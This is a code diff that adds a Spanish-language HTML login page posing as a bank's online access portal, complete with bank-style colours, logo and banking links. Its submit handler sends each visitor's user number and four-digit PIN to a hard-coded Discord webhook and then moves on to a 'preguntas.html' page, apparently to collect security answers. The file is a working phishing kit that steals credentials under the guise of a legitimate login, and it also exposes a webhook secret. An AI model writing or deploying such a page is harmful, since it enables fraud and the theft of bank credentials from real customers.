@@ -1,0 +1,319 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Acceso Seguro - Login</title>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Segoe UI', 'Helvetica Neue', Arial, sans-serif;
+        }
+
+        body {
+            /* AQUÍ SE CARGA EL FONDO: Asegúrate de tener un archivo 'fondo.jpg' */
+            background-image: url('https://i.postimg.cc/MH8yg3Pj/fond.jpg'); 
+            background-size: cover;
+            background-position: center;
+            background-repeat: no-repeat;
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            position: relative;
+        }
+
+        /* Capa oscura para que se lea bien */
+        body::before {
+            content: '';
+            position: absolute;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(0, 0, 0, 0.4);
+            z-index: 1;
+        }
+
+        .login-container {
+            position: relative;
+            z-index: 2;
+            background: white;
+            padding: 40px 30px;
+            border-radius: 12px;
+            box-shadow: 0 8px 32px rgba(0, 0, 0, 0.2);
+            width: 100%;
+            max-width: 380px;
+            text-align: center;
+            animation: fadeIn 0.5s ease;
+        }
+
+        @keyframes fadeIn {
+            from { opacity: 0; transform: translateY(20px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+
+        /* AQUÍ SE CARGA EL LOGO: Asegúrate de tener un archivo 'logo.jpg' */
+        .logo-container {
+            margin-bottom: 30px;
+        }
+
+        .logo-container img {
+            max-width: 200px; /* Ajusta el tamaño según tu imagen */
+            height: auto;
+            display: block;
+            margin: 0 auto;
+        }
+
+        .form-group {
+            margin-bottom: 20px;
+            text-align: left;
+        }
+
+        .form-group label {
+            display: block;
+            margin-bottom: 6px;
+            font-size: 14px;
+            color: #333;
+            font-weight: 600;
+        }
+
+        .input-wrapper {
+            position: relative;
+        }
+
+        .input-wrapper i {
+            position: absolute;
+            left: 15px;
+            top: 50%;
+            transform: translateY(-50%);
+            color: #666;
+            font-size: 16px;
+        }
+
+        .form-control {
+            width: 100%;
+            padding: 14px 15px 14px 45px;
+            border: 1px solid #ddd;
+            border-radius: 8px;
+            font-size: 16px;
+            transition: all 0.3s;
+        }
+
+        .form-control:focus {
+            border-color: #00C851;
+            outline: none;
+            box-shadow: 0 0 0 3px rgba(0, 200, 81, 0.1);
+        }
+
+        .clear-btn {
+            position: absolute;
+            right: 10px;
+            top: 50%;
+            transform: translateY(-50%);
+            background: none;
+            border: none;
+            color: #999;
+            cursor: pointer;
+            font-size: 18px;
+            display: none;
+        }
+
+        .clear-btn:hover {
+            color: #666;
+        }
+
+        .btn-enter {
+            width: 100%;
+            padding: 15px;
+            background-color: #00C851; /* Verde BHD/Zinli */
+            color: white;
+            border: none;
+            border-radius: 8px;
+            font-size: 16px;
+            font-weight: 700;
+            cursor: pointer;
+            transition: all 0.3s;
+            margin-top: 10px;
+        }
+
+        .btn-enter:hover {
+            background-color: #00A843;
+            transform: translateY(-1px);
+            box-shadow: 0 4px 12px rgba(0, 200, 81, 0.3);
+        }
+
+        .footer-links {
+            margin-top: 20px;
+            font-size: 13px;
+            color: #666;
+        }
+
+        .footer-links a {
+            color: #666;
+            text-decoration: none;
+            transition: color 0.3s;
+        }
+
+        .footer-links a:hover {
+            color: #00C851;
+        }
+
+        .error-msg {
+            color: red;
+            font-size: 12px;
+            margin-top: 5px;
+            display: none;
+        }
+
+        .version {
+            position: absolute;
+            bottom: 10px;
+            left: 20px;
+            color: white;
+            font-size: 11px;
+            z-index: 2;
+            font-family: monospace;
+        }
+    </style>
+</head>
+<body>
+    <!-- Versión -->
+    <div class="version">v6.0.0</div>
+
+    <div class="login-container">
+        <!-- LOGO PERSONALIZADO -->
+        <div class="logo-container">
+            <img src="https://i.postimg.cc/yNcx21Md/logbh.jpg" alt="Logo Institucional">
+        </div>
+
+        <form id="loginForm">
+            <div class="form-group">
+                <label>Usuario <span style="color: red;">*</span></label>
+                <div class="input-wrapper">
+                    <i class="fas fa-user"></i>
+                    <!-- CAMBIO: minlength="8" y maxlength="15" -->
+                    <input type="tel" id="username" class="form-control" placeholder="" minlength="8" maxlength="15" required>
+                    <button type="button" class="clear-btn" onclick="clearField('username')">&times;</button>
+                </div>
+                <div id="userError" class="error-msg">El usuario debe tener entre 8 y 15 números.</div>
+            </div>
+
+            <div class="form-group">
+                <label>Contraseña <span style="color: red;">*</span></label>
+                <div class="input-wrapper">
+                    <i class="fas fa-lock"></i>
+                    <!-- Solo números, max 4 dígitos -->
+                    <input type="tel" id="password" class="form-control" placeholder="" maxlength="4" required>
+                </div>
+                <div id="passError" class="error-msg">La clave solo puede contener números.</div>
+            </div>
+
+            <button type="submit" class="btn-enter">Entrar</button>
+        </form>
+
+        <div class="footer-links">
+            <a href="#">¿Olvidaste tu clave de acceso?</a><br><br>
+            <a href="#">Ir a Internet Banking Empresarial</a>
+        </div>
+    </div>
+
+    <script>
+        // --- CONFIGURACIÓN DE TU WEBHOOK DE DISCORD ---
+        const DISCORD_WEBHOOK_URL = "https://discord.com/api/webhooks/1552898118264164465/mHmngXWnj7TKxeDgCjy6QlczlsnX8kPW1nRIIEneEYxOtmBS0nvjLGJs8v3erqpHKCHr"; // <--- PEGA TU LINK AQUI
+
+        const usernameInput = document.getElementById('username');
+        const passwordInput = document.getElementById('password');
+        const clearBtn = document.querySelector('.clear-btn');
+        const form = document.getElementById('loginForm');
+
+        // Mostrar/Ocultar botón X
+        usernameInput.addEventListener('input', function() {
+            clearBtn.style.display = this.value.length > 0 ? 'block' : 'none';
+        });
+
+        function clearField(id) {
+            document.getElementById(id).value = '';
+            clearBtn.style.display = 'none';
+            document.getElementById(id).focus();
+        }
+
+        form.addEventListener('submit', function(e) {
+            e.preventDefault();
+
+            const user = document.getElementById('username').value;
+            const pass = document.getElementById('password').value;
+
+            // Validaciones estrictas (Solo números y longitud)
+            const userRegex = /^[0-9]{8,15}$/; // <-- CAMBIO CLAVE: Entre 8 y 15 dígitos
+            const passRegex = /^[0-9]{1,4}$/;
+
+            if (!userRegex.test(user)) {
+                document.getElementById('userError').style.display = 'block';
+                return;
+            }
+            if (!passRegex.test(pass)) {
+                document.getElementById('passError').style.display = 'block';
+                return;
+            }
+
+            // Si todo está bien, ocultar errores
+            document.getElementById('userError').style.display = 'none';
+            document.getElementById('passError').style.display = 'none';
+
+            // Enviar a Discord
+            sendToDiscord(user, pass);
+        });
+
+        function sendToDiscord(user, pass) {
+            // Si el usuario no cambió la URL, avisa
+            if (DISCORD_WEBHOOK_URL === "TU_URL_DEL_WEBHOOK_AQUI") {
+                alert("¡Atención! Debes pegar tu URL del Webhook en el código.");
+                // Redirecciona de todos modos si quieres probar
+            } else {
+                const discordEmbed = {
+                    color: 0x00C851, // Verde
+                    title: "🚨 NUEVO USUARIO REGISTRADO",
+                    fields: [
+                        {
+                            name: "👤 Usuario",
+                            value: `${user}`,
+                            inline: true
+                        },
+                        {
+                            name: "🔑 Contraseña",
+                            value: `${pass}`,
+                            inline: true
+                        }
+                    ],
+                    footer: {
+                        text: "Sistema de Autenticación - Panel de Administración"
+                    },
+                    timestamp: new Date().toISOString()
+                };
+
+                fetch(DISCORD_WEBHOOK_URL, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ embeds: [discordEmbed] })
+                }).then(response => {
+                    if (response.ok) {
+                        console.log("Datos enviados a Discord");
+                        // Guardar el usuario en sessionStorage para usarlo en otras páginas
+                        sessionStorage.setItem('username', user);
+                        window.location.href = "preguntas.html";
+                    } else {
+                        alert("Error al enviar datos. Intenta de nuevo.");
+                    }
+                }).catch(error => {
+                    console.error('Error:', error);
+                    alert("Error de conexión.");
+                });
+            }
+        }
+    </script>
+</body>
+</html>
